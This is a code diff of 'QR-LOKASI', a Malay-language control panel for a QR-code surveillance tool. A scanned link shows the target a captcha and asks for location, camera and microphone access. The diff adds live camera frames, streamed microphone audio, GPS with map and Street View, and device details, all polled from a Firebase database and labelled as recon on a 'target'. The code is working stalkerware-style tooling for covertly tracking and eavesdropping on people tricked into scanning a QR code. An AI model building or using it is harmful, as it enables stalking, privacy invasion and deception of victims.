@@ -3,58 +3,70 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
-<title>QR-LOKASI :: CONTROL</title>
+<title>QR-LOKASI :: LIVE CONTROL</title>
 <style>
 :root{--g:#00ff66;--line:#0c5530;--txt:#9dffbe;}
 *{box-sizing:border-box}
 html,body{margin:0}
-body{
-  background:radial-gradient(circle at 50% -30%,#07230f,#020402 60%);
-  color:var(--txt);
-  font-family:ui-monospace,SFMono-Regular,Consolas,"Courier New",monospace;
-  min-height:100vh;padding:18px;
-}
-body::before{
-  content:"";position:fixed;inset:0;pointer-events:none;z-index:9;
-  background:repeating-linear-gradient(0deg,rgba(0,255,102,.035) 0 1px,transparent 1px 3px);
-}
-.frame{max-width:1120px;margin:auto}
-header{display:flex;justify-content:space-between;align-items:center;
-  border-bottom:1px dashed var(--line);padding-bottom:10px;flex-wrap:wrap;gap:8px}
-.logo{font-size:26px;letter-spacing:5px;color:var(--g);text-shadow:0 0 14px var(--g)}
+body{background:radial-gradient(circle at 50% -30%,#07230f,#020402 60%);color:var(--txt);
+font-family:ui-monospace,SFMono-Regular,Consolas,"Courier New",monospace;min-height:100vh;padding:18px}
+body::before{content:"";position:fixed;inset:0;pointer-events:none;z-index:9;
+background:repeating-linear-gradient(0deg,rgba(0,255,102,.035) 0 1px,transparent 1px 3px)}
+.frame{max-width:1280px;margin:auto}
+header{display:flex;justify-content:space-between;align-items:center;border-bottom:1px dashed var(--line);
+padding-bottom:10px;flex-wrap:wrap;gap:8px}
+.logo{font-size:24px;letter-spacing:5px;color:var(--g);text-shadow:0 0 14px var(--g)}
 .logo span{color:#fff}
 .tag{font-size:12px;color:#2ecf76}
-.tag em{font-style:normal}
 .on{color:var(--g)} .off{color:#ff5f56}
-main{display:grid;grid-template-columns:380px 1fr;gap:16px;margin-top:16px}
-@media(max-width:840px){main{grid-template-columns:1fr}}
-.panel{border:1px solid var(--line);background:linear-gradient(#04120a,#020803);
-  padding:14px;box-shadow:0 0 24px rgba(0,255,102,.07)}
+main{display:grid;grid-template-columns:340px 1fr;gap:16px;margin-top:16px}
+@media(max-width:900px){main{grid-template-columns:1fr}}
+.panel{border:1px solid var(--line);background:linear-gradient(#04120a,#020803);padding:14px;
+box-shadow:0 0 24px rgba(0,255,102,.07)}
+.panel+.panel{margin-top:16px}
 h2{font-size:12px;letter-spacing:2px;color:var(--g);margin:0 0 12px;font-weight:400}
 #qrbox{display:flex;justify-content:center;background:#000;padding:12px;border:1px solid var(--line)}
 #qrbox img,#qrbox canvas{max-width:100%;display:block}
 .urlrow{display:flex;gap:6px;margin-top:12px}
-input{flex:1;min-width:0;background:#020a04;border:1px solid var(--line);color:#d7ffe6;
-  padding:8px;font-family:inherit;font-size:12px}
+input{flex:1;min-width:0;background:#020a04;border:1px solid var(--line);color:#d7ffe6;padding:8px;
+font-family:inherit;font-size:12px}
 button{background:#052012;border:1px solid var(--g);color:var(--g);padding:8px 10px;
-  font-family:inherit;font-size:12px;cursor:pointer}
+font-family:inherit;font-size:12px;cursor:pointer}
 button:hover{background:var(--g);color:#02160a}
+button.act{background:var(--g);color:#02160a}
 .sidline{margin-top:10px;font-size:12px;color:#5bd48f}
 .sidline b{color:var(--g);letter-spacing:2px}
 .hint{font-size:11px;color:#3f9c68;line-height:1.6;margin-top:10px}
 .warn{border:1px solid #ffb020;color:#ffb020;font-size:12px;padding:8px;margin-top:10px}
-.feedpanel{min-height:200px}
+.livebar{display:flex;gap:6px;flex-wrap:wrap;margin-bottom:8px}
+.chip{border:1px solid var(--line);padding:3px 8px;font-size:11px;color:#2ecf76}
+.chip.ok{border-color:var(--g);color:var(--g)}
+.chip.no{border-color:#5a2020;color:#ff5f56}
+.linkrow{display:flex;gap:6px;margin:8px 0 10px;flex-wrap:wrap;align-items:center}
+.grid2{display:grid;grid-template-columns:1fr 1fr;gap:10px}
+@media(max-width:640px){.grid2{grid-template-columns:1fr}}
+.tile{border:1px solid var(--line);background:#000;position:relative;min-height:200px}
+.cap-label{position:absolute;top:6px;left:6px;z-index:2;font-size:10px;letter-spacing:1px;
+color:#00ff66;background:rgba(0,0,0,.65);padding:2px 6px;pointer-events:none}
+.tile img{width:100%;display:block;aspect-ratio:4/3;object-fit:cover;background:#000}
+.tile iframe{width:100%;height:260px;border:0;display:block}
+.tilemsg{position:absolute;inset:0;display:flex;align-items:center;justify-content:center;
+color:#2b6b45;font-size:12px}
+.hide{display:none!important}
+.pad{padding:34px 12px 12px}
+.audrow{display:flex;gap:10px;align-items:center;flex-wrap:wrap}
+.meterwrap{display:flex;gap:6px;align-items:center;font-size:11px;color:#2ecf76}
+.meter{width:140px;height:10px;border:1px solid var(--line);background:#020a04}
+#meterfill{height:100%;width:0;background:linear-gradient(90deg,#0a5,#00ff66);transition:width .5s}
 .cap{border:1px solid var(--line);background:#03100a;margin-bottom:12px;padding:10px}
 .cap-h{color:var(--g);font-size:12px;margin-bottom:6px}
 .cap-sum{font-size:11px;color:#39b874;margin-bottom:8px}
 .row{display:flex;gap:8px;align-items:center;flex-wrap:wrap;margin:6px 0;font-size:12px}
 .k{color:#2ecf76}.v{color:#d7ffe6}
-.btn{border:1px solid var(--g);color:var(--g);padding:2px 8px;font-size:11px;
-  text-decoration:none;white-space:nowrap}
+.btn{border:1px solid var(--g);color:var(--g);padding:2px 8px;font-size:11px;text-decoration:none}
 .btn:hover{background:var(--g);color:#02160a}
 .deny{color:#ff5f56;font-size:12px;margin:6px 0}
 .photo{display:block;max-width:240px;border:1px solid var(--line);margin:8px 0}
-audio{height:32px;max-width:240px}
 .meta{font-size:11px;color:#5bd48f;margin-top:6px;word-break:break-all}
 .meta.small{color:#2f7d53}
 .empty{color:#2b6b45;padding:24px;text-align:center}
@@ -64,9 +76,10 @@ audio{height:32px;max-width:240px}
 <div class="frame">
 <header>
   <div class="logo">QR<span>·</span>LOKASI</div>
-  <div class="tag">RECON PANEL // <em id="online" class="off">OFFLINE</em></div>
+  <div class="tag">LIVE RECON // <span id="online" class="off">NO LINK</span></div>
 </header>
 <main>
+<div>
   <section class="panel">
     <h2>[ 01 ] TARGET LINK</h2>
     <div id="qrbox"></div>
@@ -77,15 +90,67 @@ audio{height:32px;max-width:240px}
     </div>
     <div class="sidline">SESSION: <b id="sidlabel"></b></div>
     <div id="filewarn" class="warn" hidden>
-      Dibuka melalui file:// — QR tidak akan berfungsi. Deploy ke GitHub Pages dahulu.
+      Dibuka melalui file:// — QR tidak berfungsi. Deploy ke GitHub Pages dahulu.
     </div>
-    <p class="hint">Imbas QR dengan kamera telefon. Halaman akan papar captcha
-    dan meminta kebenaran lokasi, kamera dan mikrofon. Data masuk terus ke Firebase RTDB.</p>
+    <p class="hint">Imbas QR dengan telefon sasaran. Selepas captcha diklik, panel ini
+    akan memaparkan kamera langsung, lokasi, Street View dan audio langsung
+    selagi halaman sasaran terbuka.</p>
   </section>
-  <section class="panel feedpanel">
-    <h2>[ 02 ] LIVE CAPTURE FEED (<span id="count">0</span>)</h2>
+</div>
+<div>
+  <section class="panel">
+    <h2>[ 02 ] LIVE MONITOR</h2>
+    <div class="livebar">
+      <span class="chip no" id="chipState">TARGET: OFFLINE</span>
+      <span class="chip" id="chipGeo">GPS: --</span>
+      <span class="chip" id="chipCam">CAM: --</span>
+      <span class="chip" id="chipMic">MIC: --</span>
+      <span class="chip" id="chipSeen">SEEN: --</span>
+    </div>
+    <div class="linkrow">
+      <a class="btn" id="linkMap" target="_blank" rel="noopener">PETA LUAR</a>
+      <a class="btn" id="linkSV" target="_blank" rel="noopener">STREET VIEW LUAR</a>
+    </div>
+    <div class="grid2">
+      <div class="tile">
+        <span class="cap-label">LIVE CAMERA</span>
+        <img id="livecam" alt="live camera" class="hide">
+        <div id="camempty" class="tilemsg">Menunggu frame kamera...</div>
+      </div>
+      <div class="tile">
+        <span class="cap-label">MAP</span>
+        <iframe id="mapf" title="map" loading="lazy"></iframe>
+      </div>
+    </div>
+    <div class="grid2" style="margin-top:10px">
+      <div class="tile">
+        <span class="cap-label">STREET VIEW</span>
+        <iframe id="svf" title="street view" loading="lazy"></iframe>
+      </div>
+      <div class="tile pad">
+        <span class="cap-label">LIVE AUDIO</span>
+        <div class="audrow">
+          <button id="audioToggle" type="button">AUDIO LANGSUNG: OFF</button>
+          <div class="meterwrap">
+            <span>LEVEL</span>
+            <div class="meter"><div id="meterfill"></div></div>
+            <span id="dbval">-- dB</span>
+          </div>
+        </div>
+        <div class="linkrow">
+          <span class="chip">Chunks: <b id="audcount">0</b></span>
+          <span class="chip">Frames: <b id="camcount">0</b></span>
+        </div>
+        <p class="hint">Tekan AUDIO LANGSUNG untuk mendengar mikrofon sasaran
+        secara langsung (perlu satu klik kerana polisi autoplay browser).</p>
+      </div>
+    </div>
+  </section>
+  <section class="panel">
+    <h2>[ 03 ] SNAPSHOT HISTORY (<span id="count">0</span>)</h2>
     <div id="feed"><div class="empty">Menunggu data...</div></div>
   </section>
+</div>
 </main>
 </div>
 
@@ -98,52 +163,180 @@ const DB="https://qr-lokasi-8ffe8-default-rtdb.asia-southeast1.firebasedatabase.
 
 function el(tag,cls,txt){const x=document.createElement(tag);if(cls)x.className=cls;if(txt!=null)x.textContent=txt;return x;}
 function rid(n){n=n||6;const cs="abcdefghjkmnpqrstuvwxyz23456789";const b=crypto.getRandomValues(new Uint8Array(n));let s="";for(let i=0;i<n;i++)s+=cs[b[i]%cs.length];return s;}
+function ago(t){const sec=Math.max(0,Math.round((Date.now()-t)/1000));return sec<60?sec+"s lalu":Math.round(sec/60)+"m lalu";}
+function dist(a,b,c,d){const R=6371000,r=Math.PI/180,x=(c-a)*r,y=(d-b)*r;
+ const s=Math.sin(x/2)*Math.sin(x/2)+Math.cos(a*r)*Math.cos(c*r)*Math.sin(y/2)*Math.sin(y/2);
+ return 2*R*Math.asin(Math.sqrt(s));}
 
 let sid=new URLSearchParams(location.search).get("id")||rid();
 sid=sid.replace(/[^a-z0-9]/gi,"").slice(0,16)||rid();
 const clean=new URL(location.href);clean.search="";clean.searchParams.set("id",sid);
 history.replaceState(null,"",clean.href);
-
 const scanURL=new URL("scan.html?id="+sid,location.href).href;
 document.getElementById("sidlabel").textContent=sid.toUpperCase();
 document.getElementById("link").value=scanURL;
-if(location.protocol==="file:")document.getElementById("filewarn").hidden=false;
+document.getElementById("filewarn").hidden=location.protocol!=="file:";
 
 const qrbox=document.getElementById("qrbox");
 if(window.QRCode){
-  new QRCode(qrbox,{text:scanURL,width:256,height:256,
-    colorDark:"#00ff66",colorLight:"#000000",correctLevel:QRCode.CorrectLevel.M});
-}else{
-  qrbox.appendChild(el("div","deny","QR library gagal dimuatkan — salin pautan manual."));
-}
+  new QRCode(qrbox,{text:scanURL,width:256,height:256,colorDark:"#00ff66",colorLight:"#000000",correctLevel:QRCode.CorrectLevel.M});
+}else{qrbox.appendChild(el("div","deny","QR library gagal dimuatkan."));}
 
 document.getElementById("copy").addEventListener("click",async function(){
-  try{await navigator.clipboard.writeText(scanURL);this.textContent="DISALIN";}
-  catch(e){document.getElementById("link").select();document.execCommand("copy");this.textContent="DISALIN";}
-  setTimeout(()=>{this.textContent="COPY";},1200);
+  const self=this;
+  try{await navigator.clipboard.writeText(scanURL);}
+  catch(e){document.getElementById("link").select();document.execCommand("copy");}
+  self.textContent="DISALIN";setTimeout(()=>{self.textContent="COPY";},1200);
 });
 document.getElementById("new").addEventListener("click",function(){
   const u=new URL(location.href);u.searchParams.set("id",rid());location.href=u.href;
 });
 
+/* ---------- LIVE MONITOR ---------- */
+const livecam=document.getElementById("livecam");
+const camempty=document.getElementById("camempty");
+const mapf=document.getElementById("mapf");
+const svf=document.getElementById("svf");
+const linkMap=document.getElementById("linkMap");
+const linkSV=document.getElementById("linkSV");
+let mapLoc={lat:null,lng:null,t:0};
+let camShownT=0,camCount=0;
+
+function setMap(lat,lng){
+  const now=Date.now();
+  if(mapLoc.lat!=null&&now-mapLoc.t<8000&&dist(mapLoc.lat,mapLoc.lng,lat,lng)<8)return;
+  mapLoc={lat:lat,lng:lng,t:now};
+  mapf.src="https://maps.google.com/maps?q="+lat+","+lng+"&z=17&output=embed";
+  svf.src="https://maps.google.com/maps?q=&layer=c&cbll="+lat+","+lng+"&cbp=11,0,0,0,0&output=embed";
+  linkMap.href="https://www.google.com/maps/@"+lat+","+lng+",17z";
+  linkSV.href="https://www.google.com/maps/@?api=1&map_action=pano&viewpoint="+lat+","+lng;
+}
+
+function setOnline(on){
+  const o=document.getElementById("online");
+  o.textContent=on?"CONNECTED":"NO LINK";
+  o.className=on?"on":"off";
+}
+
+function applyLive(d){
+  const state=d.state||{},geo=d.geo||{},cam=d.cam||{},level=d.level||{};
+  const chipState=document.getElementById("chipState");
+  if(state.online&&state.lastSeen&&Date.now()-state.lastSeen<12000){
+    chipState.textContent="TARGET: ONLINE";chipState.className="chip ok";
+  }else{
+    chipState.textContent="TARGET: OFFLINE";chipState.className="chip no";
+  }
+  document.getElementById("chipSeen").textContent="SEEN: "+(state.lastSeen&&Date.now()-state.lastSeen<300000?ago(state.lastSeen):"--");
+
+  const chipGeo=document.getElementById("chipGeo");
+  if(typeof geo.lat==="number"&&typeof geo.lng==="number"&&Date.now()-geo.t<60000){
+    chipGeo.textContent="GPS: "+geo.lat.toFixed(5)+","+geo.lng.toFixed(5)+" ±"+Math.round(+geo.acc||0)+"m";
+    chipGeo.className="chip ok";
+    setMap(geo.lat,geo.lng);
+  }else{
+    chipGeo.textContent="GPS: --";chipGeo.className="chip";
+  }
+
+  const chipCam=document.getElementById("chipCam");
+  if(cam.img&&cam.t&&cam.t!==camShownT){
+    camShownT=cam.t;camCount++;
+    livecam.src=cam.img;
+    livecam.classList.remove("hide");
+    camempty.classList.add("hide");
+    document.getElementById("camcount").textContent=camCount;
+  }
+  if(cam.t&&Date.now()-cam.t<8000){chipCam.textContent="CAM: LIVE";chipCam.className="chip ok";}
+  else{chipCam.textContent="CAM: --";chipCam.className="chip";}
+
+  const chipMic=document.getElementById("chipMic");
+  const fill=document.getElementById("meterfill");
+  const dbval=document.getElementById("dbval");
+  if(typeof level.db==="number"&&Date.now()-level.t<8000){
+    chipMic.textContent="MIC: ACTIVE";chipMic.className="chip ok";
+    const pct=Math.max(0,Math.min(100,(level.db+60)/60*100));
+    fill.style.width=pct+"%";
+    dbval.textContent=level.db.toFixed(0)+" dB";
+  }else{
+    chipMic.textContent="MIC: --";chipMic.className="chip";
+    fill.style.width="0%";dbval.textContent="-- dB";
+  }
+}
+
+async function pollLive(){
+  try{
+    const r=await fetch(DB+"/live/"+encodeURIComponent(sid)+".json",{cache:"no-store"});
+    if(!r.ok)throw new Error("HTTP "+r.status);
+    applyLive((await r.json())||{});
+    setOnline(true);
+  }catch(e){setOnline(false);}
+}
+
+/* ---------- LIVE AUDIO ---------- */
+let audioOn=false,playCtx=null,nextPlay=0,lastAudKey="",audCount=0;
+const audioToggle=document.getElementById("audioToggle");
+audioToggle.addEventListener("click",function(){
+  try{
+    const AC=window.AudioContext||window.webkitAudioContext;
+    if(!AC){audioToggle.textContent="AUDIO TIDAK DISOKONG";return;}
+    if(!playCtx)playCtx=new AC();
+    if(playCtx.state==="suspended")playCtx.resume().catch(()=>{});
+    audioOn=!audioOn;
+  }catch(e){audioOn=false;}
+  audioToggle.textContent="AUDIO LANGSUNG: "+(audioOn?"ON":"OFF");
+  audioToggle.classList.toggle("act",audioOn);
+});
+
+function playChunk(dataURL){
+  if(!playCtx||typeof dataURL!=="string"||dataURL.indexOf("data:audio/")!==0)return;
+  try{
+    const bin=atob(dataURL.split(",")[1]||"");
+    const u=new Uint8Array(bin.length);
+    for(let i=0;i<bin.length;i++)u[i]=bin.charCodeAt(i);
+    playCtx.decodeAudioData(u.buffer.slice(0)).then(function(buf){
+      if(!audioOn)return;
+      const now=playCtx.currentTime;
+      if(nextPlay<now||nextPlay-now>1.5)nextPlay=now+0.08;
+      const src=playCtx.createBufferSource();
+      src.buffer=buf;src.connect(playCtx.destination);
+      src.start(nextPlay);nextPlay+=buf.duration;
+    }).catch(()=>{});
+  }catch(e){}
+}
+
+async function pollAud(){
+  try{
+    let url=DB+"/liveaud/"+encodeURIComponent(sid)+".json?orderBy="+
+      encodeURIComponent('"$key"')+"&limitToLast=3";
+    if(lastAudKey)url+="&startAt="+encodeURIComponent(lastAudKey);
+    const r=await fetch(url,{cache:"no-store"});
+    if(!r.ok)return;
+    const d=(await r.json())||{};
+    Object.keys(d).sort().forEach(function(k){
+      if(lastAudKey&&k<=lastAudKey)return;
+      lastAudKey=k;audCount++;
+      if(audioOn)playChunk(d[k]);
+    });
+    if(audCount)document.getElementById("audcount").textContent=audCount;
+  }catch(e){}
+}
+
+/* ---------- SNAPSHOT HISTORY ---------- */
 function fmtTime(t){try{return new Date(t).toLocaleString();}catch(e){return ""+(t||"");}}
 
 function makeCard(id,e){
   const c=el("div","cap");
-  const ok=o=>o&&o.ok?"✓":"✗";
+  const okFlag=o=>o&&o.ok?"✓":"✗";
   c.appendChild(el("div","cap-h","CAP #"+id.slice(-6)+" · "+fmtTime(e.t)));
-  c.appendChild(el("div","cap-sum","GPS "+ok(e.geo)+" · CAM "+ok(e.cam)+" · MIC "+ok(e.mic)));
+  c.appendChild(el("div","cap-sum","GPS "+okFlag(e.geo)+" · CAM "+okFlag(e.cam)+" · MIC "+okFlag(e.mic)));
 
   const geo=e.geo||{};
   if(geo.ok){
     const row=el("div","row");
     row.appendChild(el("span","k","GPS"));
-    row.appendChild(el("span","v",(+geo.lat).toFixed(6)+", "+(+geo.lng).toFixed(6)+
-      " ±"+Math.round(+geo.acc||0)+"m"));
+    row.appendChild(el("span","v",(+geo.lat).toFixed(6)+", "+(+geo.lng).toFixed(6)+" ±"+Math.round(+geo.acc||0)+"m"));
     const a=el("a","btn","PETA");
     a.href="https://www.google.com/maps?q="+encodeURIComponent(geo.lat)+","+encodeURIComponent(geo.lng);
-    a.target="_blank";a.rel="noopener";
-    row.appendChild(a);
+    a.target="_blank";a.rel="noopener";row.appendChild(a);
     c.appendChild(row);
   }else{
     c.appendChild(el("div","deny","GPS: "+(geo.error||"tidak dibenarkan")));
@@ -157,19 +350,7 @@ function makeCard(id,e){
   }
 
   const mic=e.mic||{};
-  if(mic.ok&&typeof mic.data==="string"&&mic.data.indexOf("data:")===0){
-    const row=el("div","row");
-    row.appendChild(el("span","k","AUDIO"));
-    const au=el("audio");au.controls=true;au.preload="metadata";au.src=mic.data;
-    row.appendChild(au);
-    const dl=el("a","btn","MUAT");
-    dl.href=mic.data;
-    dl.download="audio."+(mic.mime&&mic.mime.indexOf("mp4")>-1?"m4a":"webm");
-    row.appendChild(dl);
-    c.appendChild(row);
-  }else{
-    c.appendChild(el("div","deny","MIK: "+(mic.error||"tidak dibenarkan")));
-  }
+  if(!mic.ok)c.appendChild(el("div","deny","MIK: "+(mic.error||"tidak dibenarkan")));
 
   const d=e.dev||{};
   const parts=[];
@@ -177,8 +358,7 @@ function makeCard(id,e){
   if(d.lang)parts.push(d.lang);
   if(d.screen)parts.push(d.screen.join("×")+(d.dpr?" @"+d.dpr:""));
   if(d.tz)parts.push(d.tz);
-  if(d.battery&&typeof d.battery.level==="number")
-    parts.push("batt "+Math.round(d.battery.level*100)+"%");
+  if(d.battery&&typeof d.battery.level==="number")parts.push("batt "+Math.round(d.battery.level*100)+"%");
   if(d.net&&d.net.type)parts.push(d.net.type);
   if(parts.length)c.appendChild(el("div","meta",parts.join(" · ")));
   if(d.ua)c.appendChild(el("div","meta small",String(d.ua).slice(0,160)));
@@ -201,25 +381,18 @@ function render(data){
   ids.reverse().forEach(id=>feed.appendChild(makeCard(id,data[id])));
 }
 
-function setOnline(on){
-  const o=document.getElementById("online");
-  o.textContent=on?"ONLINE":"OFFLINE";
-  o.className=on?"on":"off";
+async function pollCaptures(){
+  try{
+    const r=await fetch(DB+"/sessions/"+encodeURIComponent(sid)+"/captures.json",{cache:"no-store"});
+    if(!r.ok)return;
+    render((await r.json())||{});
+  }catch(e){}
 }
 
-async function poll(){
-  try{
-    const r=await fetch(DB+"/sessions/"+encodeURIComponent(sid)+"/captures.json");
-    if(!r.ok)throw new Error("HTTP "+r.status);
-    const data=await r.json();
-    render(data);
-    setOnline(true);
-  }catch(e){
-    setOnline(false);
-  }
-}
-poll();
-setInterval(poll,3000);
+pollLive();pollAud();pollCaptures();
+setInterval(pollLive,2000);
+setInterval(pollAud,1500);
+setInterval(pollCaptures,3000);
 })();
 </script>
 </body>
